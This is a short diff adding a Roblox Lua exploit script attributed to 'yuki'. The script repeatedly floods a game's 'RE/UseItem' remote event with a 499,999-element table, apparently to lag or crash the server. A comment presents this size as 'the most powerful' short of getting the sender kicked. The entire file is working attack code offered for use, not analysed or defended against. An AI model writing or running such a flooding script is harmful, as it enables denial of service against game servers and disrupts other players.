@@ -1,0 +1,5 @@
+-- by yuki
+local payload=table.create(499999,{}) -- more will kick you, change to any you want, the current one is the most powerful in this method
+while task.wait(0.1) do
+game:GetService("ReplicatedStorage").Packages.Net["RE/UseItem"]:FireServer(payload)
+end
